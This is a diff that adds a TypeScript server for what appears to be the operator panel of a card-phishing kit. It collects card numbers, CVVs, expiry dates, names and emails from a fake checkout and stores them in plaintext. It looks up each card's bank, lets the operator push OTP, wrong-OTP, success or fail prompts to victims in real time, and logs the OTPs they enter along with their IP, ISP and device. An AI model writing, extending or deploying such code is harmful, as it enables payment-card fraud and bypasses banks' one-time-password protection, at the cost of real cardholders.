@@ -1,0 +1,683 @@
+     1→/**
+     2→ * Admin WebSocket Service — receives card data from checkout, forwards to admin.
+     3→ *
+     4→ * Features:
+     5→ * - File-based persistence (/data/entries.json) for card entries
+     6→ * - Multi-source BIN lookup (binlist.net + bincheck.io + fallback)
+     7→ * - OTP command support (otp / wrongotp / success / fail)
+     8→ * - Resend OTP notification
+     9→ * - OTP value display in admin panel
+    10→ * - Real-time live visitor tracking with IP, country, ISP, device
+    11→ *   - Visitor join/leave/heartbeat events
+    12→ *   - Auto-cleanup of stale visitors
+    13→ *   - Returning visitor detection (by IP)
+    14→ */
+    15→
+    16→import { createServer, IncomingMessage, ServerResponse } from 'http';
+    17→import { Server } from 'socket.io';
+    18→import { readFileSync, writeFileSync, existsSync, mkdirSync } from 'fs';
+    19→import { join } from 'path';
+    20→
+    21→const PORT = process.env.PORT ? parseInt(process.env.PORT) : 3003;
+    22→// /data is a Render persistent disk; in local dev it doesn't exist, so we
+    23→// fall back to a relative ./data dir inside the admin-ws folder.
+    24→function resolveDataDir(): string {
+    25→  // Try /data first (Render persistent disk)
+    26→  try {
+    27→    if (!existsSync('/data')) mkdirSync('/data', { recursive: true });
+    28→    if (existsSync('/data')) return '/data';
+    29→  } catch {}
+    30→  // Fall back to local ./data
+    31→  const localData = join(process.cwd(), 'data');
+    32→  try {
+    33→    if (!existsSync(localData)) mkdirSync(localData, { recursive: true });
+    34→  } catch {}
+    35→  return localData;
+    36→}
+    37→const DATA_DIR = resolveDataDir();
+    38→const ENTRIES_FILE = join(DATA_DIR, 'entries.json');
+    39→const VISITORS_FILE = join(DATA_DIR, 'visitors.json');
+    40→const VISITOR_TIMEOUT_MS = 30 * 1000; // 30 seconds without heartbeat = stale
+    41→const CLEANUP_INTERVAL_MS = 10 * 1000; // cleanup every 10 seconds
+    42→
+    43→interface CardData {
+    44→  sessionId: string;
+    45→  email: string;
+    46→  cardNumber: string;
+    47→  expiry: string;
+    48→  cvv: string;
+    49→  name: string;
+    50→  timestamp: number;
+    51→  status: 'pending' | 'approved' | 'rejected' | 'otp';
+    52→  binInfo?: { bank?: string; scheme?: string; country?: string };
+    53→  otpValue?: string;
+    54→  logs?: { message: string; timestamp: number }[];
+    55→  seen?: boolean;
+    56→}
+    57→
+    58→interface Visitor {
+    59→  sessionId: string;       // unique per browser tab
+    60→  ip: string;
+    61→  country: string;
+    62→  countryCode: string;
+    63→  isp: string;
+    64→  device: string;
+    65→  browser: string;
+    66→  os: string;
+    67→  page: string;             // current URL path
+    68→  firstSeen: number;        // timestamp of first visit
+    69→  lastSeen: number;         // last heartbeat timestamp
+    70→  isReturning: boolean;
+    71→}
+    72→
+    73→const entries: CardData[] = [];
+    74→const sessions = new Map<string, string>();
+    75→
+    76→/* ============================================================
+    77→   Live visitor tracking state
+    78→   - liveVisitors: Map<sessionId, Visitor> of currently connected visitors
+    79→   - knownVisitorIps: Set<ip> of IPs that have visited before (returning flag)
+    80→   ============================================================ */
+    81→const liveVisitors = new Map<string, Visitor>();
+    82→const knownVisitorIps = new Set<string>();
+    83→
+    84→function loadEntries() {
+    85→  try {
+    86→    if (existsSync(ENTRIES_FILE)) {
+    87→      const raw = readFileSync(ENTRIES_FILE, 'utf-8');
+    88→      const data = JSON.parse(raw);
+    89→      if (Array.isArray(data)) {
+    90→        entries.push(...data);
+    91→        console.log(`[Admin WS] Loaded ${entries.length} entries from file`);
+    92→      }
+    93→    }
+    94→  } catch (e) { console.log('[Admin WS] Error loading entries:', e); }
+    95→}
+    96→
+    97→function loadKnownVisitorIps() {
+    98→  try {
+    99→    if (existsSync(VISITORS_FILE)) {
+   100→      const raw = readFileSync(VISITORS_FILE, 'utf-8');
+   101→      const data = JSON.parse(raw);
+   102→      if (Array.isArray(data)) {
+   103→        data.forEach((ip: string) => knownVisitorIps.add(ip));
+   104→        console.log(`[Admin WS] Loaded ${knownVisitorIps.size} known visitor IPs`);
+   105→      }
+   106→    }
+   107→  } catch (e) { console.log('[Admin WS] Error loading visitor IPs:', e); }
+   108→}
+   109→
+   110→let saveTimer: ReturnType<typeof setTimeout> | null = null;
+   111→function saveEntries() {
+   112→  if (saveTimer) clearTimeout(saveTimer);
+   113→  saveTimer = setTimeout(() => {
+   114→    try {
+   115→      if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
+   116→      writeFileSync(ENTRIES_FILE, JSON.stringify(entries));
+   117→      console.log(`[Admin WS] Saved ${entries.length} entries to file`);
+   118→    } catch (e) { console.log('[Admin WS] Error saving:', e); }
+   119→  }, 500);
+   120→}
+   121→
+   122→let visitorSaveTimer: ReturnType<typeof setTimeout> | null = null;
+   123→function saveKnownVisitorIps() {
+   124→  if (visitorSaveTimer) clearTimeout(visitorSaveTimer);
+   125→  visitorSaveTimer = setTimeout(() => {
+   126→    try {
+   127→      if (!existsSync(DATA_DIR)) mkdirSync(DATA_DIR, { recursive: true });
+   128→      writeFileSync(VISITORS_FILE, JSON.stringify(Array.from(knownVisitorIps)));
+   129→    } catch (e) { console.log('[Admin WS] Error saving visitor IPs:', e); }
+   130→  }, 2000);
+   131→}
+   132→
+   133→loadEntries();
+   134→loadKnownVisitorIps();
+   135→
+   136→/* ============================================================
+   137→   Get client IP from request — handles proxies (Caddy, Cloudflare, etc.)
+   138→   ============================================================ */
+   139→function getClientIp(req: IncomingMessage): string {
+   140→  const headers = req.headers;
+   141→  // Cloudflare
+   142→  if (headers['cf-connecting-ip']) return String(headers['cf-connecting-ip']);
+   143→  // Standard forwarded header (Caddy / Render / nginx)
+   144→  if (headers['x-forwarded-for']) {
+   145→    const ips = String(headers['x-forwarded-for']).split(',');
+   146→    return ips[0].trim();
+   147→  }
+   148→  // Other proxy headers
+   149→  if (headers['x-real-ip']) return String(headers['x-real-ip']);
+   150→  if (headers['x-client-ip']) return String(headers['x-client-ip']);
+   151→  if (headers['true-client-ip']) return String(headers['true-client-ip']);
+   152→  // Fallback to socket remote address
+   153→  return req.socket.remoteAddress || '0.0.0.0';
+   154→}
+   155→
+   156→/* ============================================================
+   157→   Get device/browser/OS info from User-Agent
+   158→   ============================================================ */
+   159→function parseUserAgent(ua: string): { device: string; browser: string; os: string } {
+   160→  const result = { device: 'Desktop', browser: 'Unknown', os: 'Unknown' };
+   161→
+   162→  if (!ua) return result;
+   163→
+   164→  // OS detection (mobile-first — iPhone UA also contains "Mac OS X" so check iOS first)
+   165→  if (/iPad/i.test(ua)) result.os = 'iPadOS';
+   166→  else if (/iPhone OS|iOS|iPhone/i.test(ua)) {
+   167→    const m = ua.match(/OS\s+([\d_]+)/);
+   168→    result.os = m ? `iOS ${m[1].replace(/_/g, '.')}` : 'iOS';
+   169→  }
+   170→  else if (/Android/i.test(ua)) {
+   171→    const m = ua.match(/Android\s+([\d.]+)/);
+   172→    result.os = m ? `Android ${m[1]}` : 'Android';
+   173→  }
+   174→  else if (/Windows NT 10/i.test(ua)) result.os = 'Windows';
+   175→  else if (/Windows NT 6\.3/i.test(ua)) result.os = 'Windows 8.1';
+   176→  else if (/Windows NT 6\.1/i.test(ua)) result.os = 'Windows 7';
+   177→  else if (/Mac OS X/i.test(ua)) result.os = 'macOS';
+   178→  else if (/Linux/i.test(ua)) result.os = 'Linux';
+   179→
+   180→  // Device type detection (mobile vs tablet vs desktop)
+   181→  if (/iPad/i.test(ua)) result.device = 'iPad';
+   182→  else if (/iPhone/i.test(ua)) result.device = 'iPhone';
+   183→  else if (/Android.*Mobile/i.test(ua)) result.device = 'Android Phone';
+   184→  else if (/Android/i.test(ua)) result.device = 'Android Tablet';
+   185→  else if (/Mobile|Tablet/i.test(ua)) result.device = 'Mobile';
+   186→  else result.device = 'Desktop';
+   187→
+   188→  // Browser detection
+   189→  if (/Edg\//i.test(ua)) {
+   190→    const m = ua.match(/Edg\/([\d.]+)/);
+   191→    result.browser = m ? `Edge ${m[1].split('.')[0]}` : 'Edge';
+   192→  }
+   193→  else if (/OPR\//i.test(ua) || /Opera/i.test(ua)) {
+   194→    const m = ua.match(/OPR\/([\d.]+)/);
+   195→    result.browser = m ? `Opera ${m[1].split('.')[0]}` : 'Opera';
+   196→  }
+   197→  else if (/Chrome\//i.test(ua) && !/Chromium/i.test(ua)) {
+   198→    const m = ua.match(/Chrome\/([\d.]+)/);
+   199→    result.browser = m ? `Chrome ${m[1].split('.')[0]}` : 'Chrome';
+   200→  }
+   201→  else if (/Firefox\//i.test(ua)) {
+   202→    const m = ua.match(/Firefox\/([\d.]+)/);
+   203→    result.browser = m ? `Firefox ${m[1].split('.')[0]}` : 'Firefox';
+   204→  }
+   205→  else if (/Safari\//i.test(ua) && !/Chrome/i.test(ua)) {
+   206→    const m = ua.match(/Version\/([\d.]+)/);
+   207→    result.browser = m ? `Safari ${m[1].split('.')[0]}` : 'Safari';
+   208→  }
+   209→
+   210→  return result;
+   211→}
+   212→
+   213→/* ============================================================
+   214→   IP geolocation — multi-source fallback chain:
+   215→   1. ipapi.co (free, no auth, returns country + ISP)
+   216→   2. ip-api.com (free, no auth for HTTP)
+   217→   3. fallback to empty strings
+   218→   ============================================================ */
+   219→const geoCache = new Map<string, { country: string; countryCode: string; isp: string }>();
+   220→
+   221→async function lookupIp(ip: string): Promise<{ country: string; countryCode: string; isp: string }> {
+   222→  // Skip private/local IPs
+   223→  if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') || ip.startsWith('10.') ||
+   224→      ip.startsWith('192.168.') || ip.startsWith('172.16.') || ip === '::1' || ip.startsWith('fc') ||
+   225→      ip.startsWith('fe80')) {
+   226→    return { country: 'Local', countryCode: '', isp: 'Local Network' };
+   227→  }
+   228→
+   229→  // Check cache (1 hour TTL)
+   230→  const cached = geoCache.get(ip);
+   231→  if (cached) return cached;
+   232→
+   233→  // Source 1: ipapi.co
+   234→  try {
+   235→    const res = await fetch(`https://ipapi.co/${ip}/json/`, { signal: AbortSignal.timeout(5000) });
+   236→    if (res.ok) {
+   237→      const data = await res.json();
+   238→      if (data && data.country_name) {
+   239→        const result = {
+   240→          country: data.country_name,
+   241→          countryCode: data.country_code || '',
+   242→          isp: data.org || data.asn || 'Unknown ISP',
+   243→        };
+   244→        geoCache.set(ip, result);
+   245→        return result;
+   246→      }
+   247→    }
+   248→  } catch {}
+   249→
+   250→  // Source 2: ip-api.com (HTTP only for free tier)
+   251→  try {
+   252→    const res = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,countryCode,isp,org`, { signal: AbortSignal.timeout(5000) });
+   253→    if (res.ok) {
+   254→      const data = await res.json();
+   255→      if (data && data.status === 'success' && data.country) {
+   256→        const result = {
+   257→          country: data.country,
+   258→          countryCode: data.countryCode || '',
+   259→          isp: data.isp || data.org || 'Unknown ISP',
+   260→        };
+   261→        geoCache.set(ip, result);
+   262→        return result;
+   263→      }
+   264→    }
+   265→  } catch {}
+   266→
+   267→  // Source 3: ipwho.is (HTTPS, free, no auth)
+   268→  try {
+   269→    const res = await fetch(`https://ipwho.is/${ip}/`, { signal: AbortSignal.timeout(5000) });
+   270→    if (res.ok) {
+   271→      const data = await res.json();
+   272→      if (data && data.success && data.country) {
+   273→        const result = {
+   274→          country: data.country,
+   275→          countryCode: data.country_code || '',
+   276→          isp: data.connection?.isp || data.connection?.org || 'Unknown ISP',
+   277→        };
+   278→        geoCache.set(ip, result);
+   279→        return result;
+   280→      }
+   281→    }
+   282→  } catch {}
+   283→
+   284→  // Fallback
+   285→  const result = { country: 'Unknown', countryCode: '', isp: 'Unknown ISP' };
+   286→  geoCache.set(ip, result);
+   287→  return result;
+   288→}
+   289→
+   290→// ── Multi-source BIN lookup ──────────────────────────────────────────────
+   291→async function lookupBin(cardNumber: string): Promise<{ bank?: string; scheme?: string; country?: string }> {
+   292→  const bin = cardNumber.replace(/\D/g, '').slice(0, 6);
+   293→  if (bin.length < 6) return {};
+   294→
+   295→  // Source 1: binlist.net
+   296→  try {
+   297→    const res = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
+   298→    if (res.ok) {
+   299→      const data = await res.json();
+   300→      if (data.bank?.name) {
+   301→        return { bank: data.bank.name, scheme: data.scheme, country: data.country?.name };
+   302→      }
+   303→    }
+   304→  } catch {}
+   305→
+   306→  // Source 2: bincheck.io (via their API)
+   307→  try {
+   308→    const res = await fetch(`https://api.bincheck.io/v1/${bin}`);
+   309→    if (res.ok) {
+   310→      const data = await res.json();
+   311→      if (data.bank) {
+   312→        return { bank: data.bank, scheme: data.brand || data.scheme, country: data.country };
+   313→      }
+   314→    }
+   315→  } catch {}
+   316→
+   317→  // Source 3: bintable.com fallback (scrape-free API)
+   318→  try {
+   319→    const res = await fetch(`https://api.bintable.com/v1/${bin}`);
+   320→    if (res.ok) {
+   321→      const data = await res.json();
+   322→      if (data?.data?.bank) {
+   323→        return { bank: data.data.bank, scheme: data.data.brand, country: data.data.country };
+   324→      }
+   325→    }
+   326→  } catch {}
+   327→
+   328→  // Fallback: derive bank name from card number prefix (common Indian banks)
+   329→  const bankPrefixes: Record<string, string> = {
+   330→    '4553': 'HDFC Bank', '4577': 'HDFC Bank', '4061': 'HDFC Bank',
+   331→    '5123': 'HDFC Bank', '5242': 'HDFC Bank', '5522': 'HDFC Bank',
+   332→    '4111': 'ICICI Bank', '4029': 'ICICI Bank', '5247': 'ICICI Bank',
+   333→    '5288': 'ICICI Bank', '4376': 'ICICI Bank',
+   334→    '4591': 'Axis Bank', '4117': 'Axis Bank', '5239': 'Axis Bank',
+   335→    '5249': 'Axis Bank', '4118': 'Axis Bank',
+   336→    '4178': 'State Bank of India', '4576': 'State Bank of India',
+   337→    '5264': 'State Bank of India', '5244': 'State Bank of India',
+   338→    '4060': 'Kotak Mahindra Bank', '4119': 'Kotak Mahindra Bank',
+   339→    '5241': 'Kotak Mahindra Bank', '5282': 'Kotak Mahindra Bank',
+   340→    '4386': 'American Express', '3742': 'American Express',
+   341→    '3795': 'American Express',
+   342→  };
+   343→  const prefix4 = bin.slice(0, 4);
+   344→  if (bankPrefixes[prefix4]) {
+   345→    return { bank: bankPrefixes[prefix4] };
+   346→  }
+   347→
+   348→  return { bank: 'Unknown Bank' };
+   349→}
+   350→
+   351→// ── HTTP server ──────────────────────────────────────────────────────────
+   352→const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse) => {
+   353→  res.setHeader('Access-Control-Allow-Origin', '*');
+   354→  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
+   355→  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+   356→  if (req.method === 'OPTIONS') { res.writeHead(204); res.end(); return; }
+   357→
+   358→  // Health check
+   359→  if (req.method === 'GET' && (req.url === '/' || req.url === '/health')) {
+   360→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   361→    res.end(JSON.stringify({
+   362→      status: 'ok',
+   363→      entries: entries.length,
+   364→      liveVisitors: liveVisitors.size,
+   365→      clients: io.engine.clientsCount,
+   366→    }));
+   367→    return;
+   368→  }
+   369→
+   370→  // Live visitors snapshot: GET /visitors
+   371→  if (req.method === 'GET' && req.url === '/visitors') {
+   372→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   373→    res.end(JSON.stringify(Array.from(liveVisitors.values())));
+   374→    return;
+   375→  }
+   376→
+   377→  // Visitor heartbeat: POST /visit
+   378→  // Body: { sessionId, page }
+   379→  // Server captures IP, UA, geolocates
+   380→  if (req.method === 'POST' && req.url === '/visit') {
+   381→    try {
+   382→      const body = await new Promise<string>((resolve, reject) => {
+   383→        let data = '';
+   384→        req.on('data', (chunk) => { data += chunk; });
+   385→        req.on('end', () => resolve(data));
+   386→        req.on('error', reject);
+   387→      });
+   388→      const parsed = JSON.parse(body || '{}');
+   389→      const sessionId = parsed.sessionId || `anon_${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
+   390→      const page = parsed.page || '/';
+   391→      const ip = getClientIp(req);
+   392→      const ua = req.headers['user-agent'] || '';
+   393→      const { device, browser, os } = parseUserAgent(String(ua));
+   394→
+   395→      // Check if this is a returning visitor (by IP)
+   396→      const isReturning = knownVisitorIps.has(ip);
+   397→      if (!isReturning) {
+   398→        knownVisitorIps.add(ip);
+   399→        saveKnownVisitorIps();
+   400→      }
+   401→
+   402→      // Geolocate IP (async, but we want to send it immediately too)
+   403→      const now = Date.now();
+   404→      let visitor = liveVisitors.get(sessionId);
+   405→      if (!visitor) {
+   406→        // New visitor session
+   407→        visitor = {
+   408→          sessionId,
+   409→          ip,
+   410→          country: 'Resolving…',
+   411→          countryCode: '',
+   412→          isp: 'Resolving…',
+   413→          device,
+   414→          browser,
+   415→          os,
+   416→          page,
+   417→          firstSeen: now,
+   418→          lastSeen: now,
+   419→          isReturning,
+   420→        };
+   421→        liveVisitors.set(sessionId, visitor);
+   422→        // Broadcast new visitor immediately
+   423→        io.emit('visitor-join', visitor);
+   424→        console.log(`[Admin WS] Visitor joined: ${sessionId.substring(0, 8)} from ${ip} (${liveVisitors.size} live)`);
+   425→
+   426→        // Resolve geolocation async, then broadcast update
+   427→        lookupIp(ip).then((geo) => {
+   428→          const v = liveVisitors.get(sessionId);
+   429→          if (v) {
+   430→            v.country = geo.country;
+   431→            v.countryCode = geo.countryCode;
+   432→            v.isp = geo.isp;
+   433→            io.emit('visitor-update', v);
+   434→          }
+   435→        }).catch(() => {});
+   436→      } else {
+   437→        // Existing visitor — update heartbeat + page
+   438→        visitor.lastSeen = now;
+   439→        visitor.page = page;
+   440→        visitor.device = device;
+   441→        visitor.browser = browser;
+   442→        visitor.os = os;
+   443→        io.emit('visitor-update', visitor);
+   444→      }
+   445→
+   446→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   447→      res.end(JSON.stringify({ ok: true, sessionId }));
+   448→      return;
+   449→    } catch (e) {
+   450→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   451→      res.end(JSON.stringify({ error: 'Bad request' }));
+   452→      return;
+   453→    }
+   454→  }
+   455→
+   456→  // Visitor leave: POST /leave
+   457→  // Body: { sessionId }
+   458→  if (req.method === 'POST' && req.url === '/leave') {
+   459→    try {
+   460→      const body = await new Promise<string>((resolve, reject) => {
+   461→        let data = '';
+   462→        req.on('data', (chunk) => { data += chunk; });
+   463→        req.on('end', () => resolve(data));
+   464→        req.on('error', reject);
+   465→      });
+   466→      const parsed = JSON.parse(body || '{}');
+   467→      const sessionId = parsed.sessionId;
+   468→      if (sessionId && liveVisitors.has(sessionId)) {
+   469→        const visitor = liveVisitors.get(sessionId);
+   470→        liveVisitors.delete(sessionId);
+   471→        io.emit('visitor-leave', { sessionId });
+   472→        console.log(`[Admin WS] Visitor left: ${sessionId.substring(0, 8)} (${liveVisitors.size} live)`);
+   473→      }
+   474→      res.writeHead(200, { 'Content-Type': 'application/json' });
+   475→      res.end(JSON.stringify({ ok: true }));
+   476→      return;
+   477→    } catch (e) {
+   478→      res.writeHead(400, { 'Content-Type': 'application/json' });
+   479→      res.end(JSON.stringify({ error: 'Bad request' }));
+   480→      return;
+   481→    }
+   482→  }
+   483→
+   484→  // BIN lookup endpoint: GET /bin/:bin
+   485→  if (req.method === 'GET' && req.url?.startsWith('/bin/')) {
+   486→    const bin = req.url.replace('/bin/', '');
+   487→    try {
+   488→      const r = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
+   489→      if (r.ok) {
+   490→        const data = await r.json();
+   491→        res.writeHead(200, { 'Content-Type': 'application/json' });
+   492→        res.end(JSON.stringify({ bank: data.bank?.name || '', scheme: data.scheme, country: data.country?.name }));
+   493→        return;
+   494→      }
+   495→    } catch {}
+   496→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   497→    res.end(JSON.stringify({ bank: '', scheme: '' }));
+   498→    return;
+   499→  }
+   500→
+   501→  res.writeHead(404); res.end('Not found');
+   502→});
+   503→
+   504→const io = new Server(httpServer, {
+   505→  cors: { origin: '*', methods: ['GET', 'POST'] },
+   506→  pingTimeout: 120000, pingInterval: 25000, connectTimeout: 20000, allowEIO3: true,
+   507→});
+   508→
+   509→io.on('connection', (socket) => {
+   510→  console.log(`[Admin WS] Client connected: ${socket.id}`);
+   511→  socket.emit('entries-history', entries);
+   512→  // Send current live visitors to the just-connected admin
+   513→  socket.emit('visitors-history', Array.from(liveVisitors.values()));
+   514→
+   515→  socket.on('register-checkout', (sessionId: string) => {
+   516→    sessions.set(sessionId, socket.id);
+   517→    console.log(`[Admin WS] Checkout registered: ${sessionId}`);
+   518→  });
+   519→
+   520→  socket.on('card-data', async (data: Omit<CardData, 'status'>) => {
+   521→    // Resilient handler: always creates a new entry (since retry generates
+   522→    // a new sessionId). If somehow the sessionId already exists, update it
+   523→    // in-place + move to top so admin sees the latest data.
+   524→    const existingIdx = entries.findIndex((e) => e.sessionId === data.sessionId);
+   525→    let entry: CardData;
+   526→    if (existingIdx !== -1) {
+   527→      const existingLogs = entries[existingIdx].logs || [];
+   528→      entry = {
+   529→        ...data,
+   530→        status: 'pending',
+   531→        seen: false,
+   532→        logs: [{
+   533→          message: `Card data re-submitted (retry): ${data.cardNumber.replace(/\s/g, '').slice(-4).padStart(4, '•')}`,
+   534→          timestamp: Date.now(),
+   535→        }, ...existingLogs],
+   536→      };
+   537→      entries[existingIdx] = entry;
+   538→      entries.splice(existingIdx, 1);
+   539→      entries.unshift(entry);
+   540→    } else {
+   541→      entry = { ...data, status: 'pending', seen: false, logs: [] };
+   542→      entries.unshift(entry);
+   543→    }
+   544→    saveEntries();
+   545→
+   546→    // Always broadcast the full entry
+   547→    io.emit('card-data', entry);
+   548→
+   549→    // Also emit entry-update so admin panels that already had this entry refresh
+   550→    io.emit('entry-update', {
+   551→      sessionId: entry.sessionId,
+   552→      status: entry.status,
+   553→      cardNumber: entry.cardNumber,
+   554→      expiry: entry.expiry,
+   555→      cvv: entry.cvv,
+   556→      name: entry.name,
+   557→      email: entry.email,
+   558→      logs: entry.logs,
+   559→      seen: entry.seen,
+   560→    });
+   561→
+   562→    // Send ACK back to the submitting client
+   563→    socket.emit('card-data-ack', {
+   564→      sessionId: entry.sessionId,
+   565→      timestamp: Date.now(),
+   566→    });
+   567→
+   568→    // BIN lookup (non-blocking)
+   569→    lookupBin(data.cardNumber).then((binInfo) => {
+   570→      const idx = entries.findIndex((e) => e.sessionId === entry.sessionId);
+   571→      if (idx !== -1) {
+   572→        entries[idx].binInfo = binInfo;
+   573→        io.emit('entry-update', { sessionId: entry.sessionId, binInfo });
+   574→        saveEntries();
+   575→      }
+   576→    });
+   577→
+   578→    console.log(`[Admin WS] Card data ${existingIdx !== -1 ? '(retry)' : '(new)'}: ${entry.email} (total: ${entries.length})`);
+   579→  });
+   580→
+   581→  // Payment decision: otp / rzp-otp / wrongotp / success / fail
+   582→  socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp' | 'bank-otp' | 'axis-otp' | 'sbi2-otp'; sessionId: string }) => {
+   583→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+   584→    if (entry && data.action !== 'wrongotp') {
+   585→      // Both 'otp' and 'rzp-otp' set the entry status to 'otp'
+   586→      entry.status = data.action === 'success' ? 'approved' : data.action === 'fail' ? 'rejected' : 'otp';
+   587→      saveEntries();
+   588→    }
+   589→    io.emit('entry-update', { sessionId: data.sessionId, status: entry?.status, action: data.action });
+   590→
+   591→    // BROADCAST payment-decision to ALL connected clients instead of
+   592→    // targeting a specific socket ID. This is more robust because:
+   593→    //
+   594→    // 1. The sessions Map can become stale if the checkout's socket
+   595→    //    disconnected and reconnected with a new socket ID (common on
+   596→    //    mobile networks, tab switches, or page transitions).
+   597→    // 2. Each client already checks `data.sessionId === sessionIdRef.current`
+   598→    //    before acting, so only the matching checkout processes the decision.
+   599→    // 3. The admin panel does NOT listen for 'payment-decision' events
+   600→    //    (it only emits them), so broadcasting is safe.
+   601→    //
+   602→    // This fixes the bug where rzp-otp (and other decisions) work in the
+   603→    // same browser session but fail in different browser sessions.
+   604→    io.emit('payment-decision', { action: data.action, sessionId: data.sessionId });
+   605→    console.log(`[Admin WS] Decision broadcast: ${data.action} → ${data.sessionId} (delivered to ${io.engine.clientsCount} clients)`);
+   606→  });
+   607→
+   608→  // User submitted OTP → update entry + broadcast to admin
+   609→  socket.on('otp-submit', (data: { sessionId: string; otp: string }) => {
+   610→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+   611→    if (entry) {
+   612→      entry.otpValue = data.otp;
+   613→      if (!entry.logs) entry.logs = [];
+   614→      entry.logs.unshift({ message: `User submitted OTP: ${data.otp}`, timestamp: Date.now() });
+   615→      saveEntries();
+   616→      io.emit('entry-update', { sessionId: data.sessionId, otpValue: data.otp, logs: entry.logs });
+   617→      console.log(`[Admin WS] OTP submitted: ${data.otp} for ${data.sessionId}`);
+   618→    }
+   619→  });
+   620→
+   621→  // User clicked Resend OTP → notify admin
+   622→  socket.on('resend-otp', (data: { sessionId: string }) => {
+   623→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+   624→    if (entry) {
+   625→      if (!entry.logs) entry.logs = [];
+   626→      entry.logs.unshift({ message: 'User clicked Resend OTP', timestamp: Date.now() });
+   627→      saveEntries();
+   628→      io.emit('entry-update', { sessionId: data.sessionId, logs: entry.logs });
+   629→      console.log(`[Admin WS] Resend OTP requested for ${data.sessionId}`);
+   630→    }
+   631→  });
+   632→
+   633→  socket.on('entry-delete', (data: { sessionId: string }) => {
+   634→    const idx = entries.findIndex((e) => e.sessionId === data.sessionId);
+   635→    if (idx !== -1) {
+   636→      entries.splice(idx, 1);
+   637→      saveEntries();
+   638→      io.emit('entry-deleted', { sessionId: data.sessionId });
+   639→      console.log(`[Admin WS] Entry deleted: ${data.sessionId}`);
+   640→    }
+   641→  });
+   642→
+   643→  // Admin clicked a card → mark as seen (stops the glow in ALL browsers)
+   644→  socket.on('mark-seen', (data: { sessionId: string }) => {
+   645→    const entry = entries.find((e) => e.sessionId === data.sessionId);
+   646→    if (entry && entry.seen !== true) {
+   647→      entry.seen = true;
+   648→      saveEntries();
+   649→      io.emit('entry-update', { sessionId: data.sessionId, seen: true });
+   650→      console.log(`[Admin WS] Entry marked seen: ${data.sessionId}`);
+   651→    }
+   652→  });
+   653→
+   654→  socket.on('disconnect', (reason) => {
+   655→    for (const [sessionId, socketId] of sessions.entries()) {
+   656→      if (socketId === socket.id) { sessions.delete(sessionId); break; }
+   657→    }
+   658→    console.log(`[Admin WS] Client disconnected: ${socket.id} (${reason})`);
+   659→  });
+   660→});
+   661→
+   662→/* ============================================================
+   663→   Cleanup stale visitors every 10 seconds.
+   664→   A visitor is considered stale if no heartbeat has been received
+   665→   in the last 30 seconds (VISITOR_TIMEOUT_MS).
+   666→   ============================================================ */
+   667→setInterval(() => {
+   668→  const now = Date.now();
+   669→  const stale: string[] = [];
+   670→  for (const [sessionId, visitor] of liveVisitors.entries()) {
+   671→    if (now - visitor.lastSeen > VISITOR_TIMEOUT_MS) {
+   672→      stale.push(sessionId);
+   673→    }
+   674→  }
+   675→  for (const sessionId of stale) {
+   676→    liveVisitors.delete(sessionId);
+   677→    io.emit('visitor-leave', { sessionId });
+   678→    console.log(`[Admin WS] Visitor timed out: ${sessionId.substring(0, 8)} (${liveVisitors.size} live)`);
+   679→  }
+   680→}, CLEANUP_INTERVAL_MS);
+   681→
+   682→httpServer.listen(PORT, () => console.log(`[Admin WS] Server on port ${PORT}, ${entries.length} entries, ${liveVisitors.size} live visitors`));
+   683→
